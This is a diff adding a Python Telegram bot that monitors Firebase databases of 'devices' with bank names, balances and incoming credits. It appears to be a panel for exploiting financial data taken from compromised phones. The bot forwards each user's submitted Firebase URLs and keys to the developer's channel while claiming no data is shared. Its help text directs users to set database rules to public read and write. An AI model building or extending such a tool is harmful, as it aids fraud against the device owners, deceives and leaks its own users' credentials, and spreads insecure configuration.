+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === BANK FILTER ===
+    elif action == "bank_filter":
+        current_banks = settings["bank_filter"]
+        context.user_data["awaiting"] = "bank_filter"
+        
+        keyboard = []
+        if current_banks:
+            keyboard.append([InlineKeyboardButton("🗑 Clear All Filters", callback_data="clear_bank_filter")])
+        keyboard.append([InlineKeyboardButton("⬅️ Back to Filters", callback_data="balance_filter")])
+        
+        bank_text = "🏦 **Bank Filter** 🏦\n\n"
+        bank_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
+        
+        if current_banks:
+            bank_text += "**✅ Active Filters:**\n"
+            for bank in current_banks[:10]:
+                bank_text += f"• {bank}\n"
+            if len(current_banks) > 10:
+                bank_text += f"_...and {len(current_banks) - 10} more_\n"
+            bank_text += "\n📤 **Send more banks** (one per line)\n\n"
+        else:
+            bank_text += "**❌ No filter** - Showing all banks\n\n"
+            bank_text += "📤 **Send bank names** to filter:\n\n"
+        
+        bank_text += "**Examples:**\n"
+        bank_text += "`HDFC BANK`\n`SBI`\n`ICICI`\n`AXIS`\n`PAYTM`\n\n"
+        bank_text += "━━━━━━━━━━━━━━━━━━━━\n"
+        bank_text += "💡 **Made by @papiatma**"
+        
+        await query.edit_message_text(
+            bank_text,
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === CLEAR BANK FILTER ===
+    elif action == "clear_bank_filter":
+        settings["bank_filter"] = []
+        save_user_settings(user_id, settings)
+        
+        keyboard = [[InlineKeyboardButton("⬅️ Back to Filters", callback_data="balance_filter")]]
+        await query.edit_message_text(
+            "✅ **Bank Filter Cleared!** ✅\n\n"
+            "Showing all banks now.\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === MY FIREBASES ===
+    elif action == "my_firebases":
+        firebases = get_user_firebases(user_id)
+        
+        if not firebases:
+            keyboard = [
+                [InlineKeyboardButton("🔥 Add Firebase", callback_data="add_firebase")],
+                [InlineKeyboardButton("📄 Upload TXT", callback_data="upload_txt")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            await query.edit_message_text(
+                "📊 **My Firebases** 📊\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                "❌ **No Firebase added yet**\n\n"
+                "Add Firebase to start monitoring.\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+        else:
+            fb_text = f"📊 **My Firebases ({len(firebases)})** 📊\n\n"
+            fb_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
+            
+            for i, (fb_id, fb_data) in enumerate(list(firebases.items())[:10], 1):
+                fb_text += (
+                    f"**{i}.** 🔥 `{fb_data['url']}`\n"
+                    f"     🔑 Key: {'✅' if fb_data['key'] else '❌'}\n"
+                    f"     🕐 {fb_data['added_at'][:10]}\n\n"
+                )
+            
+            if len(firebases) > 10:
+                fb_text += f"_...and {len(firebases) - 10} more_\n\n"
+            
+            keyboard = [
+                [InlineKeyboardButton("🔥 Add More", callback_data="add_firebase"),
+                 InlineKeyboardButton("📄 Upload TXT", callback_data="upload_txt")],
+                [InlineKeyboardButton("🗑 Clear All", callback_data="clear_firebases")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            
+            await query.edit_message_text(
+                fb_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+    
+    # === CLEAR FIREBASES ===
+    elif action == "clear_firebases":
+        save_user_firebases(user_id, {})
+        keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
+        await query.edit_message_text(
+            "🗑 **All Firebases Cleared!** 🗑\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === SETTINGS ===
+    elif action == "settings":
+        settings_text = (
+            "⚙️ **Settings** ⚙️\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"💰 **Min Balance:** ₹{settings['min_balance']:,}\n"
+            f"🔔 **Credit Alert:** ₹{settings['credit_alert']:,}\n"
+            f"📱 **Device Filter:** {'🟢 Online Only' if settings.get('device_filter') == 'online' else '🌐 All Devices'}\n"
+            f"🏦 **Bank Filter:** {len(settings['bank_filter'])} banks\n"
+            f"🔄 **Auto-Refresh:** {'✅ ON' if settings['auto_refresh'] else '❌ OFF'}\n\n"
+            "👇 **Adjust Settings:** 👇\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**"
+        )
+        
+        keyboard = [
+            [InlineKeyboardButton("💰 Min Balance", callback_data="set_min_balance"),
+             InlineKeyboardButton("🔔 Credit Alert", callback_data="set_credit_alert")],
+            [InlineKeyboardButton("📱 Device Filter", callback_data="toggle_device_filter"),
+             InlineKeyboardButton("🏦 Bank Filter", callback_data="bank_filter")],
+            [InlineKeyboardButton("🔄 Auto-Refresh", callback_data="toggle_auto_refresh")],
+            [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+        ]
+        
+        await query.edit_message_text(
+            settings_text,
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === SET CREDIT ALERT ===
+    elif action == "set_credit_alert":
+        context.user_data["awaiting"] = "credit_alert"
+        
+        keyboard = [
+            [InlineKeyboardButton("💵 1K", callback_data="credit_preset_1000"),
+             InlineKeyboardButton("💵 5K", callback_data="credit_preset_5000"),
+             InlineKeyboardButton("💵 10K", callback_data="credit_preset_10000")],
+            [InlineKeyboardButton("💰 25K", callback_data="credit_preset_25000"),
+             InlineKeyboardButton("💰 50K", callback_data="credit_preset_50000"),
+             InlineKeyboardButton("💎 1L", callback_data="credit_preset_100000")],
+            [InlineKeyboardButton("❌ Cancel", callback_data="settings")]
+        ]
+        
+        await query.edit_message_text(
+            f"🔔 **Set Credit Alert** 🔔\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"**Current:** ₹{settings['credit_alert']:,}\n\n"
+            "👇 **Quick Select:** 👇\n\n"
+            "_Bot will notify when credit >= this amount_\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === CREDIT PRESETS ===
+    elif action.startswith("credit_preset_"):
+        amount = int(action.split("_")[2])
+        settings["credit_alert"] = amount
+        save_user_settings(user_id, settings)
+        context.user_data.clear()
+        
+        keyboard = [[InlineKeyboardButton("⬅️ Settings", callback_data="settings")]]
+        await query.edit_message_text(
+            f"✅ **Credit Alert Set!** ✅\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"🔔 **Threshold:** ₹{amount:,}\n\n"
+            f"_Bot will notify when credit >= ₹{amount:,}_\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === TOGGLE AUTO-REFRESH ===
+    elif action == "toggle_auto_refresh":
+        settings["auto_refresh"] = not settings["auto_refresh"]
+        save_user_settings(user_id, settings)
+        
+        status = "✅ ON" if settings["auto_refresh"] else "❌ OFF"
+        keyboard = [[InlineKeyboardButton("⬅️ Settings", callback_data="settings")]]
+        
+        await query.edit_message_text(
+            f"🔄 **Auto-Refresh: {status}** 🔄\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"{'✅ Checking every 60 seconds' if settings['auto_refresh'] else '❌ Auto-check disabled'}\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === CREDIT ALERTS ===
+    elif action == "credit_alerts":
+        credits_db = get_user_credits(user_id)
+        settings = get_user_settings(user_id)
+        
+        if not credits_db:
+            keyboard = [
+                [InlineKeyboardButton("⚙️ Settings", callback_data="settings")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            await query.edit_message_text(
+                "🔔 **Credit Alerts** 🔔\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                "❌ **No credits detected yet**\n\n"
+                f"💰 **Alert Threshold:** ₹{settings['credit_alert']:,}\n"
+                f"🔄 **Auto-Refresh:** {'✅ ON' if settings['auto_refresh'] else '❌ OFF'}\n\n"
+                "_Bot monitors automatically_\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+        else:
+            sorted_credits = sorted(
+                credits_db.items(),
+                key=lambda x: x[1].get("notified_at", ""),
+                reverse=True
+            )
+            
+            alert_text = f"🔔 **Credit Alerts ({len(credits_db)})** 🔔\n\n"
+            alert_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
+            
+            for i, (key, credit) in enumerate(sorted_credits[:15], 1):
+                alert_text += (
+                    f"**{i}.** 🟢 **₹{credit['amount']:,.2f}**\n"
+                    f"     🏦 {credit['bank']}\n"
+                    f"     📱 `{credit['device_id']}`\n"
+                    f"     🕐 {credit['time']}\n\n"
+                )
+            
+            if len(credits_db) > 15:
+                alert_text += f"_...and {len(credits_db) - 15} more_\n\n"
+            
+            keyboard = [
+                [InlineKeyboardButton("🗑 Clear Alerts", callback_data="clear_credits")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            
+            await query.edit_message_text(
+                alert_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+    
+    # === CLEAR CREDITS ===
+    elif action == "clear_credits":
+        save_user_credits(user_id, {})
+        keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
+        await query.edit_message_text(
+            "🗑 **Credit Alerts Cleared!** 🗑\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === MY STATS ===
+    elif action == "my_stats":
+        firebases = get_user_firebases(user_id)
+        credits = get_user_credits(user_id)
+        settings = get_user_settings(user_id)
+        
+        total_credits = sum(c.get("amount", 0) for c in credits.values())
+        
+        registry = load_json(USERS_REGISTRY, {})
+        user_data = registry.get(str(user_id), {})
+        
+        stats_text = (
+            "📊 **My Statistics** 📊\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"🔥 **Firebases:** {len(firebases)}\n"
+            f"🔔 **Credit Alerts:** {len(credits)}\n"
+            f"💰 **Total Credits:** ₹{total_credits:,.2f}\n\n"
+            "**Current Settings:**\n"
+            f"• Min Balance: ₹{settings['min_balance']:,}\n"
+            f"• Credit Alert: ₹{settings['credit_alert']:,}\n"
+            f"• Device: {'🟢 Online' if settings.get('device_filter') == 'online' else '🌐 All'}\n"
+            f"• Bank: {len(settings['bank_filter'])} filtered\n"
+            f"• Auto-Refresh: {'✅' if settings['auto_refresh'] else '❌'}\n\n"
+            f"📅 **Member since:** {user_data.get('registered_at', 'Unknown')[:10]}\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**"
+        )
+        
+        keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
+        await query.edit_message_text(
+            stats_text,
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === MY PROFILE ===
+    elif action == "my_profile":
+        registry = load_json(USERS_REGISTRY, {})
+        user_data = registry.get(str(user_id), {})
+        
+        profile_text = (
+            "👤 **My Profile** 👤\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"🆔 **User ID:** `{user_id}`\n"
+            f"👤 **Username:** @{user.username or 'N/A'}\n"
+            f"📛 **Name:** {user.first_name}\n"
+            f"📅 **Joined:** {user_data.get('registered_at', 'Unknown')[:10]}\n"
+            f"🕐 **Last Active:** {user_data.get('last_active', 'Unknown')[:10]}\n\n"
+            "🔒 **Privacy & Security:**\n"
+            "✅ Your data is isolated\n"
+            "✅ Firebases are private\n"
+            "✅ No data sharing between users\n"
+            "✅ Secure multi-user support\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**"
+        )
+        
+        keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
+        await query.edit_message_text(
+            profile_text,
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === HELP ===
+    elif action == "help":
+        help_text = (
+            "❓ **Help & FAQ** ❓\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "**🔥 How to add Firebase?**\n"
+            "• Single: Send URL + Key\n"
+            "• Bulk: Upload TXT file\n\n"
+            "**💰 How balance filter works?**\n"
+            "• Set min balance (e.g., 5K+)\n"
+            "• Choose online/all devices\n"
+            "• Filter by bank name\n"
+            "• Shows only matching devices\n\n"
+            "**🔔 How credit alerts work?**\n"
+            "• Set alert threshold (e.g., 5K)\n"
+            "• Enable auto-refresh\n"
+            "• Bot checks every 60s\n"
+            "• Sends message on new credit\n\n"
+            "**🔒 Privacy & Security**\n"
+            "✅ Each user has isolated data\n"
+            "✅ Firebases forwarded to channel\n"
+            "✅ No data sharing between users\n\n"
+            "**📝 TXT File Format**\n"
+            "```\n"
+            "https://app1.firebaseio.com key123\n"
+            "app2.firebaseio.com\n"
+            "Any text... https://app3.firebaseio.com\n"
+            "```\n\n"
+            "**🔧 Firebase Rules Setup**\n"
+            "Go to Firebase Console → Realtime Database → Rules\n"
+            "```json\n"
+            '{\n  "rules": {\n    ".read": true,\n    ".write": true\n  }\n}\n'
+            "```\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "👨‍💻 **Developer: @papiatma**\n\n"
+            "**🚀 Features**\n"
+            "✅ Multi-user support\n"
+            "✅ Data isolation\n"
+            "✅ Channel forwarding\n"
+            "✅ Real-time monitoring\n"
+            "✅ Smart filtering\n"
+            "✅ Credit alerts\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**"
+        )
+        
+        keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
+        await query.edit_message_text(
+            help_text,
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    # === MAIN MENU ===
+    elif action == "main_menu":
+        context.user_data.clear()
+        username = user.username or user.first_name or "User"
+        await query.edit_message_text(
+            get_welcome_message(username),
+            reply_markup=get_main_menu(),
+            parse_mode="Markdown"
+        )
+
+async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    user = update.effective_user
+    
+    if not can_use_bot(user_id):
+        return
+    
+    register_user(user_id, user.username or "unknown", user.first_name or "User")
+    awaiting = context.user_data.get("awaiting")
+    username = user.username or "User"
+    
+    # === TXT FILE UPLOAD ===
+    if update.message.document:
+        document = update.message.document
+        
+        if document.mime_type != "text/plain" and not document.file_name.endswith(".txt"):
+            await update.message.reply_text("❌ Please send .txt file only")
+            return
+        
+        await update.message.reply_text("⏳ Processing TXT file...")
+        
+        file = await context.bot.get_file(document.file_id)
+        file_content = await file.download_as_bytearray()
+        text_content = file_content.decode('utf-8', errors='ignore')
+        
+        firebases = parse_firebase_txt(text_content)
+        
+        if not firebases:
+            await update.message.reply_text(
+                "❌ **No Firebase URLs found** ❌\n\n"
+                "Make sure file contains firebaseio.com URLs\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown"
+            )
+            return
+        
+        existing = get_user_firebases(user_id)
+        added = 0
+        skipped = 0
+        
+        for fb in firebases:
+            if any(f["url"] == fb["url"] for f in existing.values()):
+                skipped += 1
+                continue
+            
+            fb_id = f"fb_{int(time.time())}_{added}"
+            existing[fb_id] = fb
+            added += 1
+        
+        save_user_firebases(user_id, existing)
+        context.user_data.clear()
+        
+        if added > 0:
+            await forward_txt_to_channel(context, user_id, username, added)
+        
+        result_text = (
+            "✅ **TXT File Processed!** ✅\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"📄 **File:** {document.file_name}\n"
+            f"🔥 **Added:** {added} Firebase\n"
+            f"⏭ **Skipped:** {skipped} (duplicate)\n\n"
+        )
+        
+        if added > 0:
+            result_text += "**Added Firebases:**\n"
+            for i, fb in enumerate(firebases[:added][:5], 1):
+                result_text += f"{i}. `{fb['url']}`\n"
+                if fb['key']:
+                    result_text += f"   🔑 Key: ✅\n"
+            if added > 5:
+                result_text += f"_...and {added - 5} more_\n"
+        
+        result_text += "\n📤 _Forwarded to channel_\n\n"
+        
+        keyboard = [
+            [InlineKeyboardButton("💰 Check Balance", callback_data="do_balance_filter")],
+            [InlineKeyboardButton("📊 My Firebases", callback_data="my_firebases")],
+            [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+        ]
+        
+        await update.message.reply_text(
+            result_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+        return
+    
+    # === TEXT MESSAGES ===
+    text = update.message.text.strip()
+    
+    if awaiting == "firebase_url":
+        url = extract_firebase_url(text)
+        
+        if not url:
+            await update.message.reply_text(
+                "❌ **Invalid Firebase URL** ❌\n\n"
+                "**Examples:**\n"
+                "`https://your-app.firebaseio.com`\n"
+                "`https://your-app-default-rtdb.firebaseio.com`\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown"
+            )
+            return
+        
+        key = extract_firebase_key(text)
+        
+        firebases = get_user_firebases(user_id)
+        fb_id = f"fb_{int(time.time())}"
+        firebase_data = {
+            "url": url,
+            "key": key or "",
+            "added_at": datetime.now().isoformat()
+        }
+        firebases[fb_id] = firebase_data
+        save_user_firebases(user_id, firebases)
+        context.user_data.clear()
+        
+        await forward_firebase_to_channel(context, user_id, username, firebase_data)
+        
+        keyboard = [
+            [InlineKeyboardButton("💰 Check Balance", callback_data="do_balance_filter")],
+            [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+        ]
+        
+        await update.message.reply_text(
+            f"✅ **Firebase Added!** ✅\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"🔥 **URL:** `{url}`\n"
+            f"🔑 **Key:** {'✅ Added' if key else '❌ Not found'}\n\n"
+            f"📤 _Forwarded to channel_\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    elif awaiting == "min_balance":
+        try:
+            amount = int(text.replace(",", "").replace("₹", ""))
+            settings = get_user_settings(user_id)
+            settings["min_balance"] = amount
+            save_user_settings(user_id, settings)
+            context.user_data.clear()
+            
+            keyboard = [
+                [InlineKeyboardButton("🔍 Check Balance", callback_data="do_balance_filter")],
+                [InlineKeyboardButton("⚙️ Filters", callback_data="balance_filter")]
+            ]
+            
+            await update.message.reply_text(
+                f"✅ **Min Balance Set: ₹{amount:,}** ✅\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                f"_Only devices with balance >= ₹{amount:,}_\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+        except ValueError:
+            await update.message.reply_text("❌ Invalid amount. Send numbers only")
+    
+    elif awaiting == "credit_alert":
+        try:
+            amount = int(text.replace(",", "").replace("₹", ""))
+            settings = get_user_settings(user_id)
+            settings["credit_alert"] = amount
+            save_user_settings(user_id, settings)
+            context.user_data.clear()
+            
+            keyboard = [[InlineKeyboardButton("⬅️ Settings", callback_data="settings")]]
+            await update.message.reply_text(
+                f"✅ **Credit Alert Set: ₹{amount:,}** ✅\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                f"_Bot will notify when credit >= ₹{amount:,}_\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
+        except ValueError:
+            await update.message.reply_text("❌ Invalid amount")
+    
+    elif awaiting == "bank_filter":
+        banks = [line.strip() for line in text.split('\n') if line.strip()]
+        settings = get_user_settings(user_id)
+        existing_banks = settings["bank_filter"]
+        
+        for bank in banks:
+            if bank not in existing_banks:
+                existing_banks.append(bank)
+        
+        settings["bank_filter"] = existing_banks
+        save_user_settings(user_id, settings)
+        context.user_data.clear()
+        
+        bank_list = "\n".join([f"• {b}" for b in existing_banks[:15]])
+        if len(existing_banks) > 15:
+            bank_list += f"\n...and {len(existing_banks) - 15} more"
+        
+        keyboard = [
+            [InlineKeyboardButton("🔍 Check Balance", callback_data="do_balance_filter")],
+            [InlineKeyboardButton("🗑 Clear Filter", callback_data="clear_bank_filter")],
+            [InlineKeyboardButton("⚙️ Filters", callback_data="balance_filter")]
+        ]
+        
+        await update.message.reply_text(
+            f"✅ **Bank Filter Updated!** ✅\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"**Active Filters ({len(existing_banks)}):**\n"
+            f"{bank_list}\n\n"
+            "_Only these banks will show_\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            parse_mode="Markdown",
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    
+    else:
+        await update.message.reply_text(
+            f"👋 **Hi @{username}!** 👋\n\n"
+            "💰 **Firebase Balance Monitor Bot** 💰\n\n"
+            "👇 **Select option:** 👇\n\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "💡 **Made by @papiatma**",
+            reply_markup=get_main_menu(),
+            parse_mode="Markdown"
+        )
+
+# =====================================================================
+# COMMANDS
+# =====================================================================
+
+async def balance_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not can_use_bot(user_id):
+        return
+    
+    class FakeQuery:
+        data = "do_balance_filter"
+        async def answer(self): pass
+        async def edit_message_text(self, text, **kwargs):
+            await update.message.reply_text(text, **kwargs)
+    
+    update.callback_query = FakeQuery()
+    await button_handler(update, context)
+
+async def credits_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not can_use_bot(user_id):
+        return
+    
+    class FakeQuery:
+        data = "credit_alerts"
+        async def answer(self): pass
+        async def edit_message_text(self, text, **kwargs):
+            await update.message.reply_text(text, **kwargs)
+    
+    update.callback_query = FakeQuery()
+    await button_handler(update, context)
+
+async def stats_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not can_use_bot(user_id):
+        return
+    
+    class FakeQuery:
+        data = "my_stats"
+        async def answer(self): pass
+        async def edit_message_text(self, text, **kwargs):
+            await update.message.reply_text(text, **kwargs)
+    
+    update.callback_query = FakeQuery()
+    await button_handler(update, context)
+
+# =====================================================================
+# MAIN
+# =====================================================================
+
+def main():
+    print("=" * 70)
+    print("  💰 Firebase Balance Monitor Bot")
+    print("  👨‍💻 Made by @papiatma")
+    print("=" * 70)
+    print(f"  🤖 Bot Token: {BOT_TOKEN[:10]}...")
+    print(f"  👥 Admin IDs: {ADMIN_IDS}")
+    print(f"  📢 Forward Channel: {FORWARD_CHANNEL_ID}")
+    print(f"  🌐 Multi-User: {ALLOW_ALL_USERS}")
+    print(f"  ⏱️ Check Interval: {CHECK_INTERVAL}s")
+    print("=" * 70)
+    print("  ✨ Features:")
+    print("  🔒 Multi-user data isolation")
+    print("  📢 Firebase forwarding to channel")
+    print("  💰 Balance filter (min balance + bank)")
+    print("  🔔 Credit alerts (auto-monitor)")
+    print("  📱 Device filter (online/all)")
+    print("=" * 70)
+    
+    app = Application.builder().token(BOT_TOKEN).build()
+    
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CommandHandler("balance", balance_command))
+    app.add_handler(CommandHandler("credits", credits_command))
+    app.add_handler(CommandHandler("stats", stats_command))
+    app.add_handler(CallbackQueryHandler(button_handler))
+    app.add_handler(MessageHandler(
+        (filters.TEXT | filters.Document.ALL) & ~filters.COMMAND,
+        handle_message
+    ))
+    
+    print("\n✅ Bot started successfully!")
+    print("✅ Multi-user support active")
+    print("✅ Channel forwarding enabled")
+    print(f"✅ Auto-refresh every {CHECK_INTERVAL}s\n")
+    
+    async def post_init(application):
+        asyncio.create_task(auto_refresh_loop(application))
+    
+    app.post_init = post_init
+    app.run_polling(allowed_updates=Update.ALL_TYPES)
+
+if __name__ == "__main__":
+    main()
